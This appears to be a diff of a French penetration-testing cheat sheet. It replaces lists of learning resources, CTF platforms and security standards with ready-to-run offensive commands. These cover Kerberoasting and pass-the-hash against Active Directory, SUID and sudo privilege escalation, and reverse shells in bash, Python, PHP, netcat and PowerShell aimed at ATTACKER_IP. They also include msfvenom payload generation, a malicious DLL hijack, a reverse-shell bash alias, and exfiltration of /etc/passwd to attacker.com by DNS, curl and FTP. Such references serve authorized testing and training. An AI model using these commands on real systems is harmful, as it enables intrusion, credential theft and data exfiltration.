+Send to : Repeater → modifier → Send
+Ctrl+U : URL encode/decode
+Ctrl+Shift+U : URL encode
+
+# Decoder
+Paste raw → Smart decode détecte automatiquement
+
+# Comparer réponses
+Comparer deux réponses côte à côte (Colors)
+```
+
+---
+
+## 4. Active Directory & Kerberos
+
+### Énumération AD
+
+```bash
+# Lister utilisateurs et groupes
+ldapsearch -H ldap://dc.corp.local -D "CORP\user" -w "password" -b "DC=corp,DC=local" "(objectClass=user)" | grep sAMAccountName
+
+# Avec enum4linux
+enum4linux -a -u "CORP\user" -p "password" dc.corp.local
+
+# BloodHound collection (linuxprivchecker)
+./BloodHound-Ingestor -u user -p password -d corp.local -c "All"
+
+# impacket GetUserSPNs (Kerberoasting setup)
+GetUserSPNs.py -request -dc-ip 10.0.0.5 corp.local/user:password
+```
+
+### Kerberoasting
+
+```bash
+# Récupérer les TGS
+GetUserSPNs.py -request -dc-ip 10.0.0.5 CORP/user:password -outputfile hashes.txt
+
+# Avec crackmapexec
+crackmapexec ldap 10.0.0.5 -u user -p password --kerberoasting output.txt
+
+# Crack le hash
+hashcat -m 13100 output.txt /usr/share/wordlists/rockyou.txt --rules-file rules/best64.rule
+john --wordlist=/usr/share/wordlists/rockyou.txt output.txt
+```
+
+### AS-REP Roasting
+
+```bash
+# Utilisateurs sans pre-auth required
+GetNPUsers.py -dc-ip 10.0.0.5 CORP/ -usersfile users.txt -outputfile asrep_hashes.txt
+
+# Crack
+hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt
+```
+
+### Pass-the-Hash / Pass-the-Ticket
+
+```bash
+# PTH avec impacket psexec
+psexec.py -hashes :HASH_NTLM CORP/Administrator@target.com cmd
+
+# PTH avec CME
+crackmapexec smb 192.168.1.0/24 -u Administrator -H "hash_ntlm" -x "whoami"
+
+# Dump de tickets (Kerberos)
+export KRB5CCNAME=/tmp/admin.ccache      # Définir le ticket
+klist -c /tmp/admin.ccache                # Lister les tickets
+
+# Rubeus (Windows)
+Rubeus.exe kerberoast /outfile:hashes.txt
+Rubeus.exe dump /service:krbtgt
+```
+
+### Domain Admin check
+
+```bash
+# Lister les DA
+net group "Domain Admins" /domain
+crackmapexec ldap 10.0.0.5 -u user -p password --groups | grep "Domain Admins"
+
+# Vérifier les droits
+whoami /groups | find "Domain Admins"
+```
+
+---
+
+## 5. Linux PrivEsc
+
+### Recon rapide
+
+```bash
+# Droits sudo
+sudo -l
+sudo -l -U otheruser                    # Check droits d'un autre user
+
+# SUID exploitable
+find / -perm -4000 2>/dev/null | head -20
+# → Vérifier sur GTFOBins immédiatement
+
+# Capabilities
+getcap -r / 2>/dev/null
+# cap_setuid → privesc immédiate
+```
+
+### One-liners PrivEsc courants
+
+```bash
+# Python SUID
+python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+
+# Perl SUID
+perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'
+
+# Bash SUID
+bash -p
+
+# find SUID
+find / -name "something" -exec bash -p \; -quit
+
+# vim/vi
+:!bash
+:set shell=/bin/bash|!bash
+
+# less/more
+!bash
+
+# man page
+!bash
+
+# sudo sans mdp
+sudo /bin/bash
+
+# Sudo wildcards
+sudo find / -exec /bin/bash \;
+```
+
+### Crontab exploitation
+
+```bash
+# Lister les crontabs
+for user in $(getent passwd | cut -f1 -d:); do crontab -l -u "$user" 2>/dev/null | grep -v "^#"; done
+
+# Vérifier les permissions du script
+ls -la /path/to/cron_script.sh
+
+# Si writable → remplacer par revshell
+cp /bin/bash /path/to/cron_script.sh  # ou meterpreter payload
+```
+
+### Wildcard exploitation
+
+```bash
+# PATH hijacking
+echo '/bin/bash' > /tmp/ls
+export PATH=/tmp:$PATH
+# Exécuter un script qui appelle "ls"
+
+# Argument injection
+# Si script: tar czf backup.tar.gz *
+touch -- '--checkpoint=1'
+touch -- '--checkpoint-action=exec=bash'
+```
+
+---
+
+## 6. Windows PrivEsc
+
+### Check des vulnérabilités
+
+```powershell
+# WinPEAS
+.\winPEAS.exe
+.\winPEAS.exe cmd searchprograms         # Rechercher les binaires
+
+# Sherlock (PS1)
+IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/rasta-mouse/Sherlock/master/Sherlock.ps1')
+
+# Get-SystemDriveLetter
+Get-SystemDriveLetter
+
+# ALWAYS_INSTALL_ELEVATED check
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+# Si les deux = 1 → msiexec payload
+
+# SeImpersonate privilege
+whoami /priv
+# Si SeImpersonatePrivilege → Juicy Potato
+```
+
+### Unquoted Service Path
+
+```powershell
+# Énumération
+Get-WmiObject win32_service | Where {$_.pathname -notlike '"*'} | select name,pathname
+
+# Exploitation (si writable)
+# Créer : C:\Program Files\Vulnerable Program.exe → exécuté au démarrage avec SYSTEM
+```
+
+### DLL Hijacking
+
+```powershell
+# Identifier les DLL cherchées
+.\procmon.exe
+# Filter : Path contains ".dll" AND Result contains "NOT FOUND"
+
+# Créer une DLL malveillante
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=attacker LPORT=4444 -f dll > malicious.dll
+
+# Placer dans le répertoire trouvé
+copy malicious.dll "C:\path\missing.dll"
+
+# Relancer le service
+```
+
+### Token Impersonation (Juicy Potato / PrintSpoofer)
+
+```powershell
+# Si SeImpersonate → vérifier processus SYSTEM
+Get-Process | Select Name,SessionId,UserName
+
+# Télécharger l'outil
+# https://github.com/ohpe/juicy-potato/releases
+# ou PrintSpoofer pour Windows 10/11
+
+.\JuicyPotato.exe -t * -p cmd.exe -a "/c powershell.exe -nop -w hidden -c ..."
+.\PrintSpoofer.exe -i -c powershell
+```
+
+---
+
+## 7. Transfert de fichiers
+
+### Depuis Linux vers Linux
+
+```bash
+# SCP
+scp file.txt user@target:/tmp/
+
+# Netcat (pas de scp)
+# Sender: nc -l -p 1234 < file.txt
+# Receiver: nc attacker 1234 > file.txt
+
+# Base64 (si copy-paste uniquement)
+cat file.txt | base64
+# Paste sur target: echo "base64_content" | base64 -d > file.txt
+
+# HTTP serveur
+python3 -m http.server 8000
+# curl http://attacker:8000/file.txt -o file.txt
+
+# wget/curl
+wget http://attacker:8000/file.txt
+curl http://attacker:8000/file.txt -o file.txt
+```
+
+### Depuis Windows vers Linux
+
+```powershell
+# PowerShell download
+(New-Object Net.WebClient).DownloadFile("http://attacker/file.exe", "C:\temp\file.exe")
+IEX(New-Object Net.WebClient).DownloadString("http://attacker/script.ps1")
+
+# certutil (builtin)
+certutil -urlcache -f http://attacker/file.exe file.exe
+
+# bitsadmin (builtin)
+bitsadmin /transfer mydownload /download /resume http://attacker/file.exe C:\temp\file.exe
+
+# Meterpreter upload
+upload /path/local/file.txt /path/remote/file.txt
+```
+
+### Depuis Linux vers Windows
+
+```bash
+# SMB share (Impacket)
+impacket-smbserver share $(pwd) -smb2support
+# Sur Windows: net use \\attacker\share
+# copy \\attacker\share\file.exe
+
+# HTTP simple
+python3 -m http.server 8000
+
+# FTP
+# Serveur: python -m pyftpdlib -u user -P password
+# Client (Windows): ftp attacker
+```
+
+---
+
+## 8. Reverse shells & Bind shells
+
+### One-liners bash
+
+```bash
+# Reverse shell bash
+bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1
+
+# Bind shell bash
+bash -l -i -p < /dev/tcp/0.0.0.0/PORT > /dev/tcp/ATTACKER_IP/PORT 0>&1
+
+# Python3
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKER_IP",PORT));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")'
+
+# PHP
+php -r '$sock=fsockopen("ATTACKER_IP",PORT);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+# Netcat
+nc -e /bin/sh ATTACKER_IP PORT
+# Variante: nc -l -p PORT -e /bin/sh (bind)
+
+# PowerShell (Windows)
+powershell -nop -w hidden -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',PORT);$stream = $client.GetStream();[byte[]]$buffer = 0..65535|%{0};while(($i = $stream.Read($buffer, 0, $buffer.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($buffer,0, $i);$sendback = (iex $data 2>&1 | Out-String )+'.';$sendback2 = $sendback+'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+
+### Meterpreter payloads (msfvenom)
+
+```bash
+# Linux ELF
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=attacker LPORT=4444 -f elf > shell.elf
+
+# Windows EXE
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=attacker LPORT=4444 -f exe > shell.exe
+
+# Windows stageless
+msfvenom -p windows/meterpreter_reverse_tcp LHOST=attacker LPORT=4444 -f exe > shell.exe
+
+# MacOS
+msfvenom -p osx/x86/shell_reverse_tcp LHOST=attacker LPORT=4444 -f macho > shell.macho
+
+# PowerShell
+msfvenom -p windows/meterpreter/reverse_https LHOST=attacker LPORT=443 -f psh > script.ps1
+```
+
+### Handler Metasploit
+
+```bash
+msfconsole
+use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST ATTACKER_IP
+set LPORT 4444
+exploit
+```
+
+---
+
+## 9. Cryptographie & encodage
+
+### CyberChef CLI (révolution)
+
+```bash
+# Decode base64
+echo "aGVsbG8gd29ybGQ=" | base64 -d
+
+# Encode base64
+echo "hello" | base64
+
+# ROT13
+echo "uryyb jbeyq" | tr 'a-zA-Z' 'n-za-mN-ZA-M'
+
+# Hex dump
+xxd file.bin                            # Afficher en hex
+xxd -r file.hex > file.bin              # Récréer depuis hex
+
+# MD5 / SHA256
+md5sum file.txt
+sha256sum file.txt
+echo -n "string" | sha256sum
+```
+
+### Hashcat cracking
+
+```bash
+# Cracker avec GPU
+hashcat -m 1000 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt
+
+# Règles
+hashcat -m 1000 -a 0 hashes.txt rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+# Modes brute force
+hashcat -m 1000 -a 3 hash.txt ?a?a?a?a    # Tous les chars, 4 positions
 
 # Types de hash courants
 -m 0     : MD5
 -m 100   : SHA-1
 -m 1000  : NTLM
--m 1800  : sha512crypt (Linux /etc/shadow)
+-m 1800  : sha512crypt (Linux)
 -m 3200  : bcrypt
 -m 5500  : NetNTLMv1
 -m 5600  : NetNTLMv2
--m 13100 : Kerberos TGS-REP (Kerberoasting)
--m 18200 : Kerberos AS-REP (AS-REP Roasting)
-
-# Exemple Kerberoasting
-hashcat -m 13100 ticket.hash wordlists/rockyou.txt --rules-file rules/best64.rule
+-m 13100 : Kerberos TGS (Kerberoasting)
+-m 18200 : Kerberos AS-REP
 ```
 
-**Wordlists de référence :**
-- **RockYou** : incluse dans Kali, 14M de mots de passe
-- **SecLists** : https://github.com/danielmiessler/SecLists — collection massive (mots de passe, usernames, fuzzing, payloads)
+### OpenSSL — Chiffrement
+
+```bash
+# Chiffrer fichier AES-256
+openssl enc -aes-256-cbc -in file.txt -out file.enc
+
+# Déchiffrer
+openssl enc -aes-256-cbc -d -in file.enc -out file.txt
+
+# Générer clé RSA
+openssl genrsa -out private.key 2048
+openssl rsa -in private.key -pubout -out public.key
+
+# Chiffrer avec clé publique RSA
+openssl rsautl -encrypt -inkey public.key -pubin -in file.txt -out file.enc
+
+# Déchiffrer avec clé privée
+openssl rsautl -decrypt -inkey private.key -in file.enc -out file.txt
+
+# Générer certificat auto-signé
+openssl req -x509 -newkey rsa:2048 -keyout key.pem -out cert.pem -days 365 -nodes
+```
 
 ---
 
-### Stéganographie
+## 10. Outils & configuration
 
-| Outil | URL | Usage |
-|-------|-----|-------|
-| StegSolve | https://github.com/zardus/ctf-tools/tree/master/stegsolve | Analyse de plans de bits d'images |
-| zsteg | https://github.com/zed-q/zsteg | Détection de données cachées dans PNG/BMP |
-| steghide | http://steghide.sourceforge.net | Extraction de données cachées (JPEG) |
-| binwalk | https://github.com/ReFirmLabs/binwalk | Extraction de fichiers embarqués |
-| Stegoveritas | https://github.com/bannsec/stegoVeritas | Analyse complète d'images |
-| pngcheck | http://www.libpng.org/pub/png/apps/pngcheck.html | Validation et analyse de chunks PNG |
+### Metasploit raccourcis
 
----
+```
+set RHOSTS 192.168.1.0/24
+set LHOST 192.168.1.50
+set LPORT 4444
+run / exploit
 
-## 7. Reverse Engineering & Forensics
+# Search
+search type:exploit platform:windows eternalblue
 
-### Ghidra
-**https://ghidra-sre.org**
+# Modules utiles
+run post/linux/gather/hashdump
+run post/windows/gather/credentials
+run exploit/windows/smb/ms17_010_eternalblue
+```
 
-Outil de reverse engineering développé et open sourcé par la NSA. Gratuit et très puissant.
+### Burp Suite astuces
 
-**Fonctionnalités :**
-- Désassemblage multi-architecture (x86, ARM, MIPS, PPC...)
-- Décompilation automatique en pseudo-C
-- Analyse dynamique (debug intégré)
-- Support des scripts Python/Java
-- Analyse de firmware et de bibliothèques
+```
+# Mode macro (répétition)
+Envoyer requête → ajouter au macro → répéter avec différents paramètres
 
----
+# Intruder
+Sélectionner positions ($) → Sélectionner payload type → Start attack
 
-### IDA Pro / IDA Free
-**https://hex-rays.com/ida-free/**
+# Options: Grep match, Grep extract, Grep payload
+```
 
-Le désassembleur professionnel de référence. IDA Free est disponible gratuitement pour usage non commercial.
+### SQLMap snippets
 
----
+```bash
+# Simple
+sqlmap -u "http://target/page?id=1"
 
-### Ressources RE & Forensics
+# POST data
+sqlmap -u "http://target/login" --data="user=admin&pass=*" -p pass
 
-**Analyse statique :**
+# Cookie
+sqlmap -u "http://target" --cookie="SESSIONID=abc123"
 
-| Outil | URL | Usage |
-|-------|-----|-------|
-| PEStudio | https://www.winitor.com | Analyse statique d'exécutables Windows |
-| DIE (Detect-It-Easy) | https://github.com/horsicq/Detect-It-Easy | Identifier packer, compilateur, architecture |
-| ExeinfoPE | http://exeinfo.atwebpages.com | Identification packer |
-| strings | Built-in Linux | Extraction de chaînes ASCII/Unicode |
-| radare2 | https://radare.org | Framework RE open source en CLI |
-| Binary Ninja | https://binary.ninja | Alternative moderne à IDA |
+# OS shell
+sqlmap -u "http://target?id=1" --os-shell
 
-**Analyse dynamique :**
+# Database dump
+sqlmap -u "http://target?id=1" -D db_name -T table -C column --dump
+```
 
-| Outil | URL | Usage |
-|-------|-----|-------|
-| x64dbg | https://x64dbg.com | Debugger Windows 32/64 bits (open source) |
-| OllyDbg | http://www.ollydbg.de | Debugger legacy Windows 32 bits |
-| WinDbg | Microsoft Docs | Debugger kernel Windows |
-| Process Monitor (Procmon) | Sysinternals | Activité fichier/registre/réseau en temps réel |
-| Process Hacker | https://processhacker.sourceforge.io | Visualisation avancée des processus |
+### Enum4Linux
 
-**Sandboxes en ligne :**
+```bash
+enum4linux -a 192.168.1.100
+enum4linux -u "user" -p "pass" -a 192.168.1.100
 
-| Sandbox | URL | Particularité |
-|---------|-----|--------------|
-| Any.run | https://any.run | Interactive, MITRE ATT&CK mapping |
-| Hybrid Analysis | https://www.hybrid-analysis.com | Gratuit, multi-environnements |
-| Joe Sandbox | https://www.joesandbox.com | Très détaillé, rapport complet |
-| Triage | https://tria.ge | Rapide, API disponible |
-| MalwareBazaar | https://bazaar.abuse.ch | Upload et téléchargement de malware connus |
-
-**Forensics disque & mémoire :**
-
-| Outil | URL | Usage |
-|-------|-----|-------|
-| Volatility 3 | https://github.com/volatilityfoundation/volatility3 | Analyse de dumps RAM |
-| Autopsy | https://www.autopsy.com | Interface GUI pour analyse forensics |
-| The Sleuth Kit | https://www.sleuthkit.org | CLI forensics (base d'Autopsy) |
-| FTK Imager | https://www.exterro.com | Acquisition d'image disque |
-| dd / dcfldd | Linux built-in | Copie forensique de disque |
-| YARA | https://virustotal.github.io/yara/ | Règles de détection de patterns malveillants |
+# Spécifique
+enum4linux -n 192.168.1.100              # NetBIOS
+enum4linux -S 192.168.1.100              # Shares
+enum4linux -U 192.168.1.100              # Users
+```
 
 ---
 
-## 8. Entraînement pratique — Labs & CTF
+## 11. GNS3 & Labs
 
-### TryHackMe
-**https://tryhackme.com**
+### Configuration GNS3
 
-Plateforme d'apprentissage pratique avec des rooms guidées. Idéale pour débuter.
+```
+# Installation
+sudo add-apt-repository ppa:gns3/ppa
+sudo apt update
+sudo apt install gns3-gui gns3-server
 
-**Paths recommandés :**
+# Lancer
+gns3 &
 
-| Path | Niveau | Contenu |
-|------|--------|---------|
-| Pre-Security | Débutant | Réseau, Linux, Web basics |
-| Complete Beginner | Débutant | Intro pentest, Burp, Metasploit |
-| Jr Penetration Tester | Intermédiaire | Méthodologie complète, AD |
-| SOC Level 1 | Intermédiaire | Analyse de logs, SIEM, DFIR |
-| Red Teaming | Avancé | C2, évasion, AD avancé |
-| Cyber Defense | Intermédiaire | Blue team complète |
+# Nodes populaires
+- Cisco IOS (router L3 switching)
+- Linux (Alpine, Ubuntu)
+- Debian (pour services)
+- VyOS (router + firewall open source)
+- Metasploitable (système vulnerable)
 
-**Format :** rooms thématiques, machines à explorer via VPN navigateur, pas d'installation requise.
+# Topologie basique
+Router -- Switch -- PC
+                 \-- Server
 
----
+# Snapshots utiles
+Clique droit → Snapshot → Save état avant changement majeur
+```
 
-### Hack The Box
-**https://www.hackthebox.com**
+### Docker dans GNS3
 
-La plateforme de référence pour les tests d'intrusion. Niveau plus élevé que TryHackMe.
+```
+# Images utiles
+gns3/ubuntu → Linux générique
+gns3/debian → Debian CLI
+vulnerables/web-dvwa → DVWA web vulnérable
+vulhub/* → Multiples services vulnérables
 
-**Composantes :**
+# Ajouter image Docker
+Edit → Preferences → Docker containers → New
 
-| Section | Description |
-|---------|-------------|
-| Machines | Boxes Linux/Windows à compromettre |
-| Challenges | CTF thématiques (Web, Crypto, RE, Forensics...) |
-| Pro Labs | Environnements d'entreprise complets (Offshore, RastaLabs, APTLabs) |
-| Academy | Cours structurés avec labs (HTB Academy) |
-| Battlegrounds | Compétitions en temps réel |
+# Commande lance
+docker run -it --rm ubuntu /bin/bash
+```
 
-**HTB Academy :** https://academy.hackthebox.com — cours gratuits en partie, très bien structurés.
+### Scénarios pentest GNS3
 
----
+```
+Scénario 1 — Lateral movement
+├── DMZ (Web server)
+├── Internal network (SMB)
+└── Database server
 
-### Root-Me
-**https://www.root-me.org**
+Scénario 2 — AD compromise
+├── DC (Domain Controller)
+├── File server (SMB)
+└── Workstations (Windows 10)
 
-Plateforme française avec plus de 500 challenges. Très fort sur le web et la crypto.
+Scénario 3 — Cloud-like
+├── Load balancer
+├── Web servers (multiple)
+└── Database
 
-**Catégories :**
-- Web — Client / Web — Serveur
-- Réseau
-- Cryptanalyse
-- Stéganographie
-- Forensique
-- Réaliste (scénarios d'entreprise)
-- Programmation
-- Cracking
-
-**Avantage :** contenu en français, communauté active, accessible sans abonnement payant.
-
----
-
-### PicoCTF
-**https://picoctf.org**
-
-CTF permanent organisé par Carnegie Mellon University. Orienté enseignement.
-
-**Idéal pour :** débuter les CTF, comprendre les bases sans pression de compétition.
+# Utiliser Wireshark sur lien → Analyze traffic
+```
 
 ---
 
-### VulnHub
-**https://www.vulnhub.com**
+## 12. Astuces Kali Linux
 
-Machines virtuelles volontairement vulnérables à télécharger et tester localement.
+### Installation & update
 
-**Avantage :** pratique hors ligne, accès libre, très large catalogue.
+```bash
+# Update système
+sudo apt update && sudo apt full-upgrade -y
 
----
+# Installer tools manquants
+sudo apt install -y feroxbuster amass subfinder nuclei zaproxy
 
-### OWASP WebGoat / Juice Shop
-**https://github.com/WebGoat/WebGoat**
-**https://github.com/juice-shop/juice-shop**
+# Kali rolling vs fixed
+# Rolling = dernière version, plus risqué
+# Fixed = stable, pour pentest client
+```
 
-Applications web volontairement vulnérables à déployer en local pour s'entraîner sur les vulnérabilités OWASP.
+### Wordlists par défaut
 
----
+```
+/usr/share/wordlists/
+├── rockyou.txt              (14M mots de passe)
+├── dirb/
+│   └── common.txt           (Fuzzing directories)
+├── seclists/                (SecLists complet)
+│   ├── Discovery/
+│   ├── Fuzzing/
+│   └── Payloads/
+└── wfuzz/                   (Fuzzing)
 
-### CTFtime
-**https://ctftime.org**
+# Télécharger rockyou.txt
+sudo apt install rockyou        # Si manquant, extraire depuis /usr/share/wordlists/rockyou.txt.gz
+```
 
-Calendrier et classement mondial des compétitions CTF. Indispensable pour suivre les événements.
+### Alias utiles à ajouter au ~/.bashrc
 
-**Fonctionnalités :**
-- Calendrier des CTF à venir
-- Write-ups publics après chaque compétition
-- Classement des équipes mondiales
-- Recherche par catégorie (Jeopardy, Attack-Defense, Mixed)
+```bash
+alias nmap-quick="nmap --min-rate 5000 --top-ports 1000"
+alias nmap-full="nmap -p- --min-rate 5000"
+alias http-server="python3 -m http.server 8000"
+alias rev-bash="bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"
+alias burp="java -jar /opt/burp/burpsuite.jar &"
+alias msfconsole-quick="msfconsole -r /tmp/quickstart.rc"
 
-**Write-ups :** lire les write-ups après les CTF est l'une des meilleures façons de progresser.
+# Recharger
+source ~/.bashrc
+```
 
----
+### one-liner utiles Kali
 
-### Autres labs spécialisés
+```bash
+# Grep IPs d'un scan Nmap XML
+grep "portend" scan.xml | grep "open" | awk -F'[\"=]' '{print $2}' | sort -u
 
-| Plateforme | URL | Spécialité |
-|-----------|-----|-----------|
-| PentesterLab | https://pentesterlab.com | Web, certificats de progression |
-| SANS Holiday Hack | https://www.holidayhackchallenge.com | CTF annuel SANS (excellent niveau) |
-| Pwnedlabs | https://pwnedlabs.io | Cloud (AWS, Azure) |
-| CloudGoat | https://github.com/RhinoSecurityLabs/cloudgoat | AWS vulnérable (Rhino Security) |
-| DVWA | https://github.com/digininja/DVWA | Web vulnérable (PHP classique) |
-| Metasploitable | Rapid7 | Linux vulnérable pour Metasploit |
+# Extraire IPs d'une sortie Nmap
+nmap -sn 192.168.1.0/24 -oG - | grep "Up" | awk '{print $2}'
 
----
+# Scan rapide d'une plage + vérification de ports spécifiques
+for ip in 192.168.1.{1..254}; do ping -c 1 $ip 2>/dev/null | grep "bytes from" && echo $ip is up; done
 
-## 9. GRC, Normes & Référentiels
+# Scan TCP sur port spécifique (sans nmap)
+for ip in 192.168.1.{1..254}; do timeout 1 bash -c "</dev/tcp/$ip/22" 2>/dev/null && echo $ip:22 is open; done
 
-### ANSSI
-**https://www.ssi.gouv.fr**
+# Créer reverse shell rapidement
+bash -i >& /dev/tcp/192.168.1.50/4444 0>&1
 
-L'autorité nationale française en cybersécurité. Toutes les publications sont gratuites.
+# Extraire hashes de /etc/shadow
+sudo cat /etc/shadow | cut -d: -f1,2 | sed 's/:/$2a$/' > hashes.txt
+```
 
-**Ressources ANSSI indispensables :**
+### Proxy & interceptor
 
-| Ressource | URL | Description |
-|----------|-----|-------------|
-| Guides & Recommandations | https://www.ssi.gouv.fr/entreprise/publications/guides/ | Guides techniques par thématique |
-| EBIOS RM | https://www.ssi.gouv.fr/guide/ebios-risk-manager-la-methode/ | Méthode + outil officiel |
-| SecNumAcadémie | https://secnumacademie.gouv.fr | MOOC cybersécurité gratuit + certification |
-| Panorama de la cybermenace | Annuel | Rapport de threat intelligence national |
-| Bonnes pratiques RGS | https://www.ssi.gouv.fr/entreprise/reglementation/rgs/ | Référentiel Général de Sécurité |
-| Référentiel PAMS | — | Protection des Accès avec Mots de passe |
-| Guides configuration | — | Hardening Windows, Linux, iOS, Android... |
+```bash
+# Burp en ligne de commande
+java -Dfile.encoding=UTF-8 -jar /opt/burp/burpsuite.jar --project-file=myproject.burp
 
-**Guides ANSSI particulièrement utiles :**
-- Guide d'hygiène informatique (42 mesures)
-- Recommandations de sécurité relatives à TLS
-- Recommandations relatives à l'authentification multifacteur
-- Sécurité des architectures reposant sur le cloud
-- Recommandations sur la sécurisation des systèmes Linux
+# ZAP en headless
+zaproxy -cmd -quickurl http://target -quickout report.html
 
----
+# Configurer proxy Firefox
+Settings → Network → Manual proxy → localhost:8080 (Burp)
 
-### ISO Online Browsing Platform
-**https://www.iso.org/obp/ui/**
+# mitmproxy (alternative légère)
+mitmproxy -p 8080
+mitmweb    # Web interface
 
-Consultation gratuite du titre et résumé des normes ISO. L'accès complet est payant.
+# Traffic sniffing
+tcpdump -i eth0 -w capture.pcap
+wireshark capture.pcap
+```
 
-**Normes ISO cybersécurité essentielles :**
+### Exfiltration de données (reverse)
 
-| Norme | Titre | Usage |
-|-------|-------|-------|
-| ISO/IEC 27001:2022 | SMSI — Exigences | Certification organisationnelle |
-| ISO/IEC 27002:2022 | Contrôles de sécurité | Guide d'implémentation 27001 |
-| ISO/IEC 27005:2022 | Gestion des risques | Méthode de risk management |
-| ISO/IEC 27017:2015 | Sécurité cloud | Extension 27002 pour le cloud |
-| ISO/IEC 27018:2019 | PII dans le cloud | Protection données personnelles |
-| ISO/IEC 27035 | Gestion des incidents | Processus de réponse |
-| ISO/IEC 27701:2019 | PIMS (extension RGPD) | Privacy Information Management |
+```bash
+# Envoyer fichier volé via DNS (si DNS sortant autorisé)
+nslookup $(cat /etc/passwd | base64 | tr '\n' '-') attacker.com
 
----
+# Exfiltrer via ICMP
+icmpsh.exe -t attacker_ip
 
-### NIST Cybersecurity Framework
-**https://www.nist.gov/cyberframework**
+# Exfiltrer via HTTP caché
+curl -d "@/etc/passwd" http://attacker.com/exfil.php
 
-Framework américain de référence pour la gestion de la cybersécurité. Version 2.0 publiée en 2024.
-
-**6 fonctions CSF 2.0 :**
-
-| Fonction | Description |
-|----------|-------------|
-| GOVERN | Gouvernance et stratégie cyber |
-| IDENTIFY | Inventaire des actifs, évaluation des risques |
-| PROTECT | Contrôles préventifs |
-| DETECT | Surveillance et détection |
-| RESPOND | Réponse aux incidents |
-| RECOVER | Reprise après incident |
-
-**Ressources NIST connexes :**
-
-| Publication | URL | Description |
-|------------|-----|-------------|
-| NIST SP 800-53 | https://csrc.nist.gov/publications/detail/sp/800-53/rev-5/final | Contrôles de sécurité (800+ contrôles) |
-| NIST SP 800-61 | https://csrc.nist.gov/publications/detail/sp/800-61/rev-2/final | Guide de réponse à incident |
-| NIST SP 800-115 | https://csrc.nist.gov/publications/detail/sp/800-115/final | Guide des tests de pénétration |
-| NIST SP 800-137 | — | Surveillance continue |
+# Exfiltrer via FTP caché
+ftp -s:commands.txt attacker.com
+# commands.txt contient : put /etc/passwd
+```
 
 ---
 
-### CIS Controls
-**https://www.cisecurity.org/controls**
+## Quick Command Reference
 
-18 contrôles prioritaires pour la défense cyber. Pragmatiques et orientés implémentation.
-
-**Les 18 CIS Controls v8 :**
-
-| # | Contrôle |
-|---|---------|
-| 1 | Inventaire des actifs matériels |
-| 2 | Inventaire des actifs logiciels |
-| 3 | Protection des données |
-| 4 | Configuration sécurisée |
-| 5 | Gestion des comptes |
-| 6 | Gestion des accès |
-| 7 | Gestion continue des vulnérabilités |
-| 8 | Gestion des journaux d'audit |
-| 9 | Protection des emails et navigateurs |
-| 10 | Défenses contre les malwares |
-| 11 | Récupération des données |
-| 12 | Gestion de l'infrastructure réseau |
-| 13 | Surveillance et défense réseau |
-| 14 | Sensibilisation et formation |
-| 15 | Gestion des fournisseurs de services |
-| 16 | Sécurité des applications |
-| 17 | Gestion de la réponse à incident |
-| 18 | Tests de pénétration |
-
-**CIS Benchmarks :** https://www.cisecurity.org/cis-benchmarks/
-Guides de hardening pour Windows, Linux, macOS, navigateurs, bases de données, cloud. Référence absolue en audit de configuration.
+| Besoin | Commande |
+|--------|----------|
+| Scan réseau rapide | `nmap -sn 192.168.1.0/24` |
+| Énumération complète | `nmap -A -sC -sV -p- target` |
+| Lister partages SMB | `smbclient -L //target -U ""` |
+| Reverse shell bash | `bash -i >& /dev/tcp/IP/PORT 0>&1` |
+| HTTP serveur local | `python3 -m http.server 8000` |
+| Cracker hash | `hashcat -m 1000 hash.txt rockyou.txt` |
+| Kerberoasting | `GetUserSPNs.py -request CORP/user corp.dc` |
+| Fuzzing web | `feroxbuster -u http://target -w wordlist.txt` |
+| Transfert fichier | `scp file user@target:/tmp/` |
+| Base64 decode | `echo "string" \| base64 -d` |
+| Énumération AD | `enum4linux -a 192.168.1.100` |
+| Check SUID Linux | `find / -perm -4000 2>/dev/null` |
 
 ---
 
-### Portails réglementaires
+---
 
-| Organisme | URL | Périmètre |
-|----------|-----|----------|
-| CNIL | https://www.cnil.fr | RGPD, données personnelles (France) |
-| ENISA | https://www.enisa.europa.eu | Agence européenne cybersécurité |
-| CERT-FR | https://www.cert.ssi.gouv.fr | Alertes et avis de l'ANSSI |
-| Légifrance — LPM | https://www.legifrance.gouv.fr | Texte de loi LPM |
-| EUR-Lex — NIS2 | https://eur-lex.europa.eu | Texte officiel directive NIS2 |
-| EUR-Lex — DORA | https://eur-lex.europa.eu | Texte officiel règlement DORA |
+## Bonus — Raccourcis clavier Terminal macOS pour Kali SSH
+
+Quand tu es sur Mac et que tu accèdes à Kali en SSH ou via terminal distant, les raccourcis standard changent. Voici les plus importants.
+
+### Navigation & Édition de ligne (bash / zsh)
+
+| Action | Mac | Alternative (Unix) |
+|--------|-----|-------------------|
+| Début de ligne | `Ctrl + A` | Home (pas sur Mac) |
+| Fin de ligne | `Ctrl + E` | End (pas sur Mac) |
+| Aller au mot précédent | `Esc + B` ou `Alt + ←` | Alt + B |
+| Aller au mot suivant | `Esc + F` ou `Alt + →` | Alt + F |
+| Effacer à gauche (cursor) | `Ctrl + H` | Backspace (pareil) |
